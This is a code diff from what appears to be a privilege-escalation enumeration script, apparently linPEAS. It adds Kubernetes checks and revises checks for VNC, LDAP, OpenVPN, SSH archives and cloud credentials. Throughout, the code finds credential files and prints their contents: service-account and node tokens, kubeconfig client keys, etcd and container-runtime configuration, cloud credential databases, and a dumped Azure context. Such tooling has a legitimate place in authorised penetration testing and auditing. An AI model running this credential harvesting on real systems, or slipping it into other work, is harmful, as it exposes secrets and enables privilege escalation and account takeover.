+    if ! [ "`echo \"$PSTORAGE_KUBERNETES\" | grep -E \"kubelet$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "kubelet"; fi; fi; printf "%s" "$PSTORAGE_KUBERNETES" | grep -E "kubelet$" | while IFS= read -r f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,kubelet$,${SED_RED},"; find "$f" -name "config.yaml" | while IFS= read -r ff; do ls -ld "$ff" | sed -${E} "s,config.yaml,${SED_RED},"; cat "$ff" 2>/dev/null | grep -IEv "^$" | sed -${E} "s,authentication:|authorization:|anonymous:|webhook:|readOnlyPort:|tlsCertFile:|tlsPrivateKeyFile:|staticPodPath:|podPidsLimit:|featureGates:|serverTLSBootstrap:,${SED_RED},g"; done; echo "";find "$f" -name "kubeadm-flags.env" | while IFS= read -r ff; do ls -ld "$ff" | sed -${E} "s,kubeadm-flags.env,${SED_RED},"; cat "$ff" 2>/dev/null | grep -IEv "^$" | sed -${E} "s,--(bootstrap-kubeconfig|kubeconfig|config|container-runtime-endpoint|pod-infra-container-image|image-credential-provider-config|image-credential-provider-bin-dir),${SED_RED},g"; done; echo "";find "$f" -name "*.conf" | while IFS= read -r ff; do ls -ld "$ff" | sed -${E} "s,.conf,${SED_RED},"; cat "$ff" 2>/dev/null | grep -IEv "^$" | sed -${E} "s,server:|certificate-authority-data:|client-certificate-data:|client-key-data:|token:|tokenFile:|exec:|command:,${SED_RED},g"; done; echo "";find "$f" -name "pki" | while IFS= read -r ff; do ls -ld "$ff" | sed -${E} "s,pki,${SED_RED},"; find "$f" -name "*.pem" | while IFS= read -r ff; do ls -ld "$ff" | sed -${E} "s,.pem,${SED_RED},"; done; echo "";find "$f" -name "*.key" | while IFS= read -r ff; do ls -ld "$ff" | sed -${E} "s,.key,${SED_RED},"; done; echo "";done; echo "";find "$f" -name "kubernetes.io~secret" | while IFS= read -r ff; do ls -ld "$ff" | sed -${E} "s,kubernetes.io~secret,${SED_RED},"; find "$f" -name "*" | while IFS= read -r ff; do ls -ld "$ff" | sed -${E} "s,.*,${SED_RED},"; cat "$ff" 2>/dev/null | grep -IEv "^$" | sed -${E} "s,.*,${SED_RED},g"; done; echo "";done; echo "";find "$f" -name "kubernetes.io~projected" | while IFS= read -r ff; do ls -ld "$ff" | sed -${E} "s,kubernetes.io~projected,${SED_RED},"; find "$f" -name "*" | while IFS= read -r ff; do ls -ld "$ff" | sed -${E} "s,.*,${SED_RED},"; cat "$ff" 2>/dev/null | grep -IEv "^$" | sed -${E} "s,.*,${SED_RED},g"; done; echo "";done; echo "";find "$f" -name "kubernetes.io~csi" | while IFS= read -r ff; do ls -ld "$ff" | sed -${E} "s,kubernetes.io~csi,${SED_RED},"; find "$f" -name "*" | while IFS= read -r ff; do ls -ld "$ff" | sed -${E} "s,.*,${SED_RED},"; cat "$ff" 2>/dev/null | grep -IEv "^$" | sed -${E} "s,.*,${SED_RED},g"; done; echo "";done; echo "";done; echo "";
+    if ! [ "`echo \"$PSTORAGE_KUBERNETES\" | grep -E \"kube-proxy$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "kube-proxy"; fi; fi; printf "%s" "$PSTORAGE_KUBERNETES" | grep -E "kube-proxy$" | while IFS= read -r f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,kube-proxy$,${SED_RED},"; find "$f" -name "config.conf" | while IFS= read -r ff; do ls -ld "$ff" | sed -${E} "s,config.conf,${SED_RED},"; cat "$ff" 2>/dev/null | grep -IEv "^$" | sed -${E} "s,clientConnection:|kubeconfig:|server:|certificate-authority:|token:|mode:|metricsBindAddress:|healthzBindAddress:,${SED_RED},g"; done; echo "";find "$f" -name "kubeconfig.conf" | while IFS= read -r ff; do ls -ld "$ff" | sed -${E} "s,kubeconfig.conf,${SED_RED},"; cat "$ff" 2>/dev/null | grep -IEv "^$" | sed -${E} "s,server:|certificate-authority-data:|client-certificate-data:|client-key-data:|token:|tokenFile:|exec:|command:,${SED_RED},g"; done; echo "";done; echo "";
+    if ! [ "`echo \"$PSTORAGE_KUBERNETES\" | grep -E \"kubernetes\.io$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "kubernetes.io"; fi; fi; printf "%s" "$PSTORAGE_KUBERNETES" | grep -E "kubernetes\.io$" | while IFS= read -r f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,kubernetes\.io$,${SED_RED},"; find "$f" -name "serviceaccount" | while IFS= read -r ff; do ls -ld "$ff" | sed -${E} "s,serviceaccount,${SED_RED},"; find "$f" -name "token" | while IFS= read -r ff; do ls -ld "$ff" | sed -${E} "s,token,${SED_RED},"; done; echo "";find "$f" -name "namespace" | while IFS= read -r ff; do ls -ld "$ff" | sed -${E} "s,namespace,${SED_RED},"; cat "$ff" 2>/dev/null | grep -IEv "^$" | sed -${E} "s,.*,${SED_RED},g"; done; echo "";find "$f" -name "ca.crt" | while IFS= read -r ff; do ls -ld "$ff" | sed -${E} "s,ca.crt,${SED_RED},"; done; echo "";done; echo "";done; echo "";
+    if ! [ "`echo \"$PSTORAGE_KUBERNETES\" | grep -E \"net\.d$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "net.d"; fi; fi; printf "%s" "$PSTORAGE_KUBERNETES" | grep -E "net\.d$" | while IFS= read -r f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,net\.d$,${SED_RED},"; find "$f" -name "*.conf" | while IFS= read -r ff; do ls -ld "$ff" | sed -${E} "s,.conf,${SED_RED},"; cat "$ff" 2>/dev/null | grep -IEv "^$" | sed -${E} "s,type|delegate|kubeconfig|token|certificate|key|endpoint|apiRoot|etcd,${SED_RED},g"; done; echo "";find "$f" -name "*.conflist" | while IFS= read -r ff; do ls -ld "$ff" | sed -${E} "s,.conflist,${SED_RED},"; cat "$ff" 2>/dev/null | grep -IEv "^$" | sed -${E} "s,type|delegate|kubeconfig|token|certificate|key|endpoint|apiRoot|etcd,${SED_RED},g"; done; echo "";done; echo "";
+    if ! [ "`echo \"$PSTORAGE_KUBERNETES\" | grep -E \"containerd$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "containerd"; fi; fi; printf "%s" "$PSTORAGE_KUBERNETES" | grep -E "containerd$" | while IFS= read -r f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,containerd$,${SED_RED},"; find "$f" -name "config.toml" | while IFS= read -r ff; do ls -ld "$ff" | sed -${E} "s,config.toml,${SED_RED},"; cat "$ff" 2>/dev/null | grep -IEv "^$" | sed -${E} "s,registry|auth|username|password|token|cert|key|endpoint|sandbox_image|privileged|plugins,${SED_RED},g"; done; echo "";find "$f" -name "hosts.toml" | while IFS= read -r ff; do ls -ld "$ff" | sed -${E} "s,hosts.toml,${SED_RED},"; cat "$ff" 2>/dev/null | grep -IEv "^$" | sed -${E} "s,server|capabilities|ca|client|skip_verify|auth,${SED_RED},g"; done; echo "";done; echo "";
+    if ! [ "`echo \"$PSTORAGE_KUBERNETES\" | grep -E \"crio$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "crio"; fi; fi; printf "%s" "$PSTORAGE_KUBERNETES" | grep -E "crio$" | while IFS= read -r f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,crio$,${SED_RED},"; find "$f" -name "*.conf" | while IFS= read -r ff; do ls -ld "$ff" | sed -${E} "s,.conf,${SED_RED},"; cat "$ff" 2>/dev/null | grep -IEv "^$" | sed -${E} "s,auth|username|password|token|cert|key|registry|endpoint|pause_image|pinns_path|conmon,${SED_RED},g"; done; echo "";done; echo "";
+    if ! [ "`echo \"$PSTORAGE_KUBERNETES\" | grep -E \"etcd$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "etcd"; fi; fi; printf "%s" "$PSTORAGE_KUBERNETES" | grep -E "etcd$" | while IFS= read -r f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,etcd$,${SED_RED},"; find "$f" -name "*.key" | while IFS= read -r ff; do ls -ld "$ff" | sed -${E} "s,.key,${SED_RED},"; done; echo "";find "$f" -name "*.pem" | while IFS= read -r ff; do ls -ld "$ff" | sed -${E} "s,.pem,${SED_RED},"; done; echo "";find "$f" -name "*.crt" | while IFS= read -r ff; do ls -ld "$ff" | sed -${E} "s,.crt,${SED_RED},"; done; echo "";find "$f" -name "*.db" | while IFS= read -r ff; do ls -ld "$ff" | sed -${E} "s,.db,${SED_RED},"; done; echo "";find "$f" -name "db" | while IFS= read -r ff; do ls -ld "$ff" | sed -${E} "s,db,${SED_RED},"; done; echo "";find "$f" -name "*.yaml" | while IFS= read -r ff; do ls -ld "$ff" | sed -${E} "s,.yaml,${SED_RED},"; cat "$ff" 2>/dev/null | grep -IEv "^$" | sed -${E} "s,listen-client-urls|listen-peer-urls|advertise-client-urls|cert-file|key-file|trusted-ca-file|client-cert-auth|auto-tls|peer-auto-tls,${SED_RED},g"; done; echo "";done; echo "";
+    if ! [ "`echo \"$PSTORAGE_KUBERNETES\" | grep -E \"origin$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "origin"; fi; fi; printf "%s" "$PSTORAGE_KUBERNETES" | grep -E "origin$" | while IFS= read -r f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,origin$,${SED_RED},"; find "$f" -name "*.kubeconfig" | while IFS= read -r ff; do ls -ld "$ff" | sed -${E} "s,.kubeconfig,${SED_RED},"; cat "$ff" 2>/dev/null | grep -IEv "^$" | sed -${E} "s,server:|certificate-authority-data:|client-certificate-data:|client-key-data:|token:|tokenFile:|exec:|command:,${SED_RED},g"; done; echo "";find "$f" -name "*.key" | while IFS= read -r ff; do ls -ld "$ff" | sed -${E} "s,.key,${SED_RED},"; done; echo "";find "$f" -name "*.pem" | while IFS= read -r ff; do ls -ld "$ff" | sed -${E} "s,.pem,${SED_RED},"; done; echo "";find "$f" -name "*.yaml" | while IFS= read -r ff; do ls -ld "$ff" | sed -${E} "s,.yaml,${SED_RED},"; cat "$ff" 2>/dev/null | grep -IEv "^$" | sed -${E} "s,token:|server:|client-certificate-data:|client-key-data:|encryption|audit|etcd|service-account|hostPath:|privileged:|oauth,${SED_RED},g"; done; echo "";done; echo "";
+    if ! [ "`echo \"$PSTORAGE_KUBERNETES\" | grep -E \"k0s$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "k0s"; fi; fi; printf "%s" "$PSTORAGE_KUBERNETES" | grep -E "k0s$" | while IFS= read -r f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,k0s$,${SED_RED},"; find "$f" -name "*.conf" | while IFS= read -r ff; do ls -ld "$ff" | sed -${E} "s,.conf,${SED_RED},"; cat "$ff" 2>/dev/null | grep -IEv "^$" | sed -${E} "s,server:|certificate-authority-data:|client-certificate-data:|client-key-data:|token:|tokenFile:|exec:|command:,${SED_RED},g"; done; echo "";find "$f" -name "token" | while IFS= read -r ff; do ls -ld "$ff" | sed -${E} "s,token,${SED_RED},"; cat "$ff" 2>/dev/null | grep -IEv "^$" | sed -${E} "s,.*,${SED_RED},g"; done; echo "";find "$f" -name "*.key" | while IFS= read -r ff; do ls -ld "$ff" | sed -${E} "s,.key,${SED_RED},"; done; echo "";find "$f" -name "*.pem" | while IFS= read -r ff; do ls -ld "$ff" | sed -${E} "s,.pem,${SED_RED},"; done; echo "";find "$f" -name "*.yaml" | while IFS= read -r ff; do ls -ld "$ff" | sed -${E} "s,.yaml,${SED_RED},"; cat "$ff" 2>/dev/null | grep -IEv "^$" | sed -${E} "s,token:|server:|client-certificate-data:|client-key-data:|encryption|audit|etcd|service-account|hostPath:|privileged:,${SED_RED},g"; done; echo "";done; echo "";
+    if ! [ "`echo \"$PSTORAGE_KUBERNETES\" | grep -E \"k3s$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "k3s"; fi; fi; printf "%s" "$PSTORAGE_KUBERNETES" | grep -E "k3s$" | while IFS= read -r f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,k3s$,${SED_RED},"; find "$f" -name "k3s.yaml" | while IFS= read -r ff; do ls -ld "$ff" | sed -${E} "s,k3s.yaml,${SED_RED},"; cat "$ff" 2>/dev/null | grep -IEv "^$" | sed -${E} "s,server:|certificate-authority-data:|client-certificate-data:|client-key-data:|token:,${SED_RED},g"; done; echo "";find "$f" -name "token" | while IFS= read -r ff; do ls -ld "$ff" | sed -${E} "s,token,${SED_RED},"; cat "$ff" 2>/dev/null | grep -IEv "^$" | sed -${E} "s,.*,${SED_RED},g"; done; echo "";find "$f" -name "*.key" | while IFS= read -r ff; do ls -ld "$ff" | sed -${E} "s,.key,${SED_RED},"; done; echo "";find "$f" -name "*.pem" | while IFS= read -r ff; do ls -ld "$ff" | sed -${E} "s,.pem,${SED_RED},"; done; echo "";find "$f" -name "*.yaml" | while IFS= read -r ff; do ls -ld "$ff" | sed -${E} "s,.yaml,${SED_RED},"; cat "$ff" 2>/dev/null | grep -IEv "^$" | sed -${E} "s,token:|server:|client-certificate-data:|client-key-data:|encryption|audit|etcd|service-account|hostPath:|privileged:,${SED_RED},g"; done; echo "";done; echo "";
+    if ! [ "`echo \"$PSTORAGE_KUBERNETES\" | grep -E \"rke2$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "rke2"; fi; fi; printf "%s" "$PSTORAGE_KUBERNETES" | grep -E "rke2$" | while IFS= read -r f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,rke2$,${SED_RED},"; find "$f" -name "rke2.yaml" | while IFS= read -r ff; do ls -ld "$ff" | sed -${E} "s,rke2.yaml,${SED_RED},"; cat "$ff" 2>/dev/null | grep -IEv "^$" | sed -${E} "s,server:|certificate-authority-data:|client-certificate-data:|client-key-data:|token:,${SED_RED},g"; done; echo "";find "$f" -name "token" | while IFS= read -r ff; do ls -ld "$ff" | sed -${E} "s,token,${SED_RED},"; cat "$ff" 2>/dev/null | grep -IEv "^$" | sed -${E} "s,.*,${SED_RED},g"; done; echo "";find "$f" -name "*.key" | while IFS= read -r ff; do ls -ld "$ff" | sed -${E} "s,.key,${SED_RED},"; done; echo "";find "$f" -name "*.pem" | while IFS= read -r ff; do ls -ld "$ff" | sed -${E} "s,.pem,${SED_RED},"; done; echo "";find "$f" -name "*.yaml" | while IFS= read -r ff; do ls -ld "$ff" | sed -${E} "s,.yaml,${SED_RED},"; cat "$ff" 2>/dev/null | grep -IEv "^$" | sed -${E} "s,token:|server:|client-certificate-data:|client-key-data:|encryption|audit|etcd|service-account|hostPath:|privileged:,${SED_RED},g"; done; echo "";done; echo "";
+    if ! [ "`echo \"$PSTORAGE_KUBERNETES\" | grep -E \"microk8s$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "microk8s"; fi; fi; printf "%s" "$PSTORAGE_KUBERNETES" | grep -E "microk8s$" | while IFS= read -r f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,microk8s$,${SED_RED},"; find "$f" -name "*.config" | while IFS= read -r ff; do ls -ld "$ff" | sed -${E} "s,.config,${SED_RED},"; cat "$ff" 2>/dev/null | grep -IEv "^$" | sed -${E} "s,server:|certificate-authority-data:|client-certificate-data:|client-key-data:|token:,${SED_RED},g"; done; echo "";find "$f" -name "known_tokens.csv" | while IFS= read -r ff; do ls -ld "$ff" | sed -${E} "s,known_tokens.csv,${SED_RED},"; cat "$ff" 2>/dev/null | grep -IEv "^$" | sed -${E} "s,.*,${SED_RED},g"; done; echo "";find "$f" -name "*.key" | while IFS= read -r ff; do ls -ld "$ff" | sed -${E} "s,.key,${SED_RED},"; done; echo "";find "$f" -name "*.crt" | while IFS= read -r ff; do ls -ld "$ff" | sed -${E} "s,.crt,${SED_RED},"; done; echo "";find "$f" -name "*.yaml" | while IFS= read -r ff; do ls -ld "$ff" | sed -${E} "s,.yaml,${SED_RED},"; cat "$ff" 2>/dev/null | grep -IEv "^$" | sed -${E} "s,token:|server:|client-certificate-data:|client-key-data:|encryption|audit|etcd|service-account|hostPath:|privileged:,${SED_RED},g"; done; echo "";done; echo "";
 fi
 
 
 if [ "$PSTORAGE_VNC" ] || [ "$DEBUG" ]; then
   print_2title "Analyzing VNC Files (limit 70)"
-    if ! [ "`echo \"$PSTORAGE_VNC\" | grep -E \"\.vnc$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found ".vnc"; fi; fi; printf "%s" "$PSTORAGE_VNC" | grep -E "\.vnc$" | while read f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,\.vnc$,${SED_RED},"; find "$f" -name "passwd" | while read ff; do ls -ld "$ff" | sed -${E} "s,passwd,${SED_RED},"; done; echo "";done; echo "";
-    if ! [ "`echo \"$PSTORAGE_VNC\" | grep -E \"vnc.*\.c.*nf.*$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "*vnc*.c*nf*"; fi; fi; printf "%s" "$PSTORAGE_VNC" | grep -E "vnc.*\.c.*nf.*$" | while read f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,vnc.*\.c.*nf.*$,${SED_RED},"; cat "$f" 2>/dev/null | grep -IEv "^$" | grep -Ev "^#" | sed -${E} "s,.*,${SED_RED},g"; done; echo "";
-    if ! [ "`echo \"$PSTORAGE_VNC\" | grep -E \"vnc.*\.ini$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "*vnc*.ini"; fi; fi; printf "%s" "$PSTORAGE_VNC" | grep -E "vnc.*\.ini$" | while read f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,vnc.*\.ini$,${SED_RED},"; done; echo "";
-    if ! [ "`echo \"$PSTORAGE_VNC\" | grep -E \"vnc.*\.txt$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "*vnc*.txt"; fi; fi; printf "%s" "$PSTORAGE_VNC" | grep -E "vnc.*\.txt$" | while read f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,vnc.*\.txt$,${SED_RED},"; cat "$f" 2>/dev/null | grep -IEv "^$" | sed -${E} "s,.*,${SED_RED},g"; done; echo "";
-    if ! [ "`echo \"$PSTORAGE_VNC\" | grep -E \"vnc.*\.xml$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "*vnc*.xml"; fi; fi; printf "%s" "$PSTORAGE_VNC" | grep -E "vnc.*\.xml$" | while read f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,vnc.*\.xml$,${SED_RED},"; cat "$f" 2>/dev/null | grep -IEv "^$" | sed -${E} "s,.*,${SED_RED},g"; done; echo "";
+    if ! [ "`echo \"$PSTORAGE_VNC\" | grep -E \"\.vnc$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found ".vnc"; fi; fi; printf "%s" "$PSTORAGE_VNC" | grep -E "\.vnc$" | while IFS= read -r f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,\.vnc$,${SED_RED},"; find "$f" -name "passwd" | while IFS= read -r ff; do ls -ld "$ff" | sed -${E} "s,passwd,${SED_RED},"; done; echo "";done; echo "";
+    if ! [ "`echo \"$PSTORAGE_VNC\" | grep -E \"vnc.*\.c.*nf.*$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "*vnc*.c*nf*"; fi; fi; printf "%s" "$PSTORAGE_VNC" | grep -E "vnc.*\.c.*nf.*$" | while IFS= read -r f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,vnc.*\.c.*nf.*$,${SED_RED},"; cat "$f" 2>/dev/null | grep -IEv "^$" | grep -Ev "^#" | sed -${E} "s,.*,${SED_RED},g"; done; echo "";
+    if ! [ "`echo \"$PSTORAGE_VNC\" | grep -E \"vnc.*\.ini$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "*vnc*.ini"; fi; fi; printf "%s" "$PSTORAGE_VNC" | grep -E "vnc.*\.ini$" | while IFS= read -r f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,vnc.*\.ini$,${SED_RED},"; done; echo "";
+    if ! [ "`echo \"$PSTORAGE_VNC\" | grep -E \"vnc.*\.txt$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "*vnc*.txt"; fi; fi; printf "%s" "$PSTORAGE_VNC" | grep -E "vnc.*\.txt$" | while IFS= read -r f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,vnc.*\.txt$,${SED_RED},"; cat "$f" 2>/dev/null | grep -IEv "^$" | sed -${E} "s,.*,${SED_RED},g"; done; echo "";
+    if ! [ "`echo \"$PSTORAGE_VNC\" | grep -E \"vnc.*\.xml$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "*vnc*.xml"; fi; fi; printf "%s" "$PSTORAGE_VNC" | grep -E "vnc.*\.xml$" | while IFS= read -r f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,vnc.*\.xml$,${SED_RED},"; cat "$f" 2>/dev/null | grep -IEv "^$" | sed -${E} "s,.*,${SED_RED},g"; done; echo "";
 fi
 
 
 if [ "$PSTORAGE_LDAP" ] || [ "$DEBUG" ]; then
   print_2title "Analyzing Ldap Files (limit 70)"
     echo "The password hash is from the {SSHA} to 'structural'"
-    if ! [ "`echo \"$PSTORAGE_LDAP\" | grep -E \"ldap$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "ldap"; fi; fi; printf "%s" "$PSTORAGE_LDAP" | grep -E "ldap$" | while read f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,ldap$,${SED_RED},"; find "$f" -name "*.bdb" | while read ff; do ls -ld "$ff" | sed -${E} "s,.bdb,${SED_RED},"; cat "$ff" 2>/dev/null | grep -IEv "^$" | grep -E -i -a -o "description.*" | sort | uniq | sed -${E} "s,administrator|password|ADMINISTRATOR|PASSWORD|Password|Administrator,${SED_RED},g"; done; echo "";done; echo "";
+    if ! [ "`echo \"$PSTORAGE_LDAP\" | grep -E \"ldap$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "ldap"; fi; fi; printf "%s" "$PSTORAGE_LDAP" | grep -E "ldap$" | while IFS= read -r f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,ldap$,${SED_RED},"; find "$f" -name "*.bdb" | while IFS= read -r ff; do ls -ld "$ff" | sed -${E} "s,.bdb,${SED_RED},"; cat "$ff" 2>/dev/null | grep -IEv "^$" | grep -E -i -a -o "description.*" | sort | uniq | sed -${E} "s,administrator|password|ADMINISTRATOR|PASSWORD|Password|Administrator,${SED_RED},g"; done; echo "";done; echo "";
 fi
 
 
 if [ "$PSTORAGE_OPENVPN" ] || [ "$DEBUG" ]; then
   print_2title "Analyzing OpenVPN Files (limit 70)"
-    if ! [ "`echo \"$PSTORAGE_OPENVPN\" | grep -E \"\.ovpn$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "*.ovpn"; fi; fi; printf "%s" "$PSTORAGE_OPENVPN" | grep -E "\.ovpn$" | while read f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,\.ovpn$,${SED_RED},"; cat "$f" 2>/dev/null | grep -IEv "^$" | grep -E "auth-user-pass.+" | sed -${E} "s,auth-user-pass.+,${SED_RED},g"; done; echo "";
+    if ! [ "`echo \"$PSTORAGE_OPENVPN\" | grep -E \"\.ovpn$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "*.ovpn"; fi; fi; printf "%s" "$PSTORAGE_OPENVPN" | grep -E "\.ovpn$" | while IFS= read -r f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,\.ovpn$,${SED_RED},"; cat "$f" 2>/dev/null | grep -IEv "^$" | grep -E "auth-user-pass.+" | sed -${E} "s,auth-user-pass.+,${SED_RED},g"; done; echo "";
 fi
 
 
 if [ "$PSTORAGE_WEB_SERVED_SSH_IDENTITY_ARCHIVES" ] || [ "$DEBUG" ]; then
   print_2title "Analyzing Web-served SSH identity archives Files (limit 70)"
-    if ! [ "`echo \"$PSTORAGE_WEB_SERVED_SSH_IDENTITY_ARCHIVES\" | grep -E \"ssh.*\.tgz$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "*ssh*.tgz"; fi; fi; printf "%s" "$PSTORAGE_WEB_SERVED_SSH_IDENTITY_ARCHIVES" | grep -E "ssh.*\.tgz$" | while read f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,ssh.*\.tgz$,${SED_RED},"; done; echo "";
-    if ! [ "`echo \"$PSTORAGE_WEB_SERVED_SSH_IDENTITY_ARCHIVES\" | grep -E \"ssh.*\.tar\.gz$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "*ssh*.tar.gz"; fi; fi; printf "%s" "$PSTORAGE_WEB_SERVED_SSH_IDENTITY_ARCHIVES" | grep -E "ssh.*\.tar\.gz$" | while read f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,ssh.*\.tar\.gz$,${SED_RED},"; done; echo "";
+    if ! [ "`echo \"$PSTORAGE_WEB_SERVED_SSH_IDENTITY_ARCHIVES\" | grep -E \"ssh.*\.tgz$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "*ssh*.tgz"; fi; fi; printf "%s" "$PSTORAGE_WEB_SERVED_SSH_IDENTITY_ARCHIVES" | grep -E "ssh.*\.tgz$" | while IFS= read -r f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,ssh.*\.tgz$,${SED_RED},"; done; echo "";
+    if ! [ "`echo \"$PSTORAGE_WEB_SERVED_SSH_IDENTITY_ARCHIVES\" | grep -E \"ssh.*\.tar\.gz$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "*ssh*.tar.gz"; fi; fi; printf "%s" "$PSTORAGE_WEB_SERVED_SSH_IDENTITY_ARCHIVES" | grep -E "ssh.*\.tar\.gz$" | while IFS= read -r f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,ssh.*\.tar\.gz$,${SED_RED},"; done; echo "";
 fi
 
 
 if [ "$PSTORAGE_CLOUD_CREDENTIALS" ] || [ "$DEBUG" ]; then
   print_2title "Analyzing Cloud Credentials Files (limit 70)"
     (pwsh -Command "Save-AzContext -Path /tmp/az-context3489ht.json" && cat /tmp/az-context3489ht.json && rm /tmp/az-context3489ht.json) || echo_not_found "pwsh"
-    if ! [ "`echo \"$PSTORAGE_CLOUD_CREDENTIALS\" | grep -E \"credentials\.db$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "credentials.db"; fi; fi; printf "%s" "$PSTORAGE_CLOUD_CREDENTIALS" | grep -E "credentials\.db$" | while read f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,credentials\.db$,${SED_RED},"; cat "$f" 2>/dev/null | grep -IEv "^$" | sed -${E} "s,.*,${SED_RED},g"; done; echo "";
-    if ! [ "`echo \"$PSTORAGE_CLOUD_CREDENTIALS\" | grep -E \"legacy_credentials\.db$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "legacy_credentials.db"; fi; fi; printf "%s" "$PSTORAGE_CLOUD_CREDENTIALS" | grep -E "legacy_credentials\.db$" | while read f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,legacy_credentials\.db$,${SED_RED},"; cat "$f" 2>/dev/null | grep -IEv "^$" | sed -${E} "s,.*,${SED_RED},g"; done; echo "";
-    if ! [ "`echo \"$PSTORAGE_CLOUD_CREDENTIALS\" | grep -E \"adc\.json$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "adc.json"; fi; fi; printf "%s" "$PSTORAGE_CLOUD_CREDENTIALS" | grep -E "adc\.json$" | while read f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,adc\.json$,${SED_RED},"; cat "$f" 2>/dev/null | grep -IEv "^$" | sed -${E} "s,.*,${SED_RED},g"; done; echo "";
-    if ! [ "`echo \"$PSTORAGE_CLOUD_CREDENTIALS\" | grep -E \"\.boto$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found ".boto"; fi; fi; printf "%s" "$PSTORAGE_CLOUD_CREDENTIALS" | grep -E "\.boto$" | while read f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,\.boto$,${SED_RED},"; cat "$f" 2>/dev/null | grep -IEv "^$" | sed -${E} "s,.*,${SED_RED},g"; done; echo "";
-    if ! [ "`echo \"$PSTORAGE_CLOUD_CREDENTIALS\" | grep -E \"\.credentials\.json$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found ".credentials.json"; fi; fi; printf "%s" "$PSTORAGE_CLOUD_CREDENTIALS" | grep -E "\.credentials\.json$" | while read f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,\.credentials\.json$,${SED_RED},"; cat "$f" 2>/dev/null | grep -IEv "^$" | sed -${E} "s,.*,${SED_RED},g"; done; echo "";
-    if ! [ "`echo \"$PSTORAGE_CLOUD_CREDENTIALS\" | grep -E \"firebase-tools\.json$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "firebase-tools.json"; fi; fi; printf "%s" "$PSTORAGE_CLOUD_CREDENTIALS" | grep -E "firebase-tools\.json$" | while read f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,firebase-tools\.json$,${SED_RED},"; cat "$f" 2>/dev/null | grep -IEv "^$" | sed -${E} "s,id_token.*|access_token.*|refresh_token.*,${SED_RED},g"; done; echo "";
-    if ! [ "`echo \"$PSTORAGE_CLOUD_CREDENTIALS\" | grep -E \"access_tokens\.db$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "access_tokens.db"; fi; fi; printf "%s" "$PSTORAGE_CLOUD_CREDENTIALS" | grep -E "access_tokens\.db$" | while read f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,access_tokens\.db$,${SED_RED},"; cat "$f" 2>/dev/null | grep -IEv "^$" | sed -${E} "s,.*,${SED_RED},g"; done; echo "";
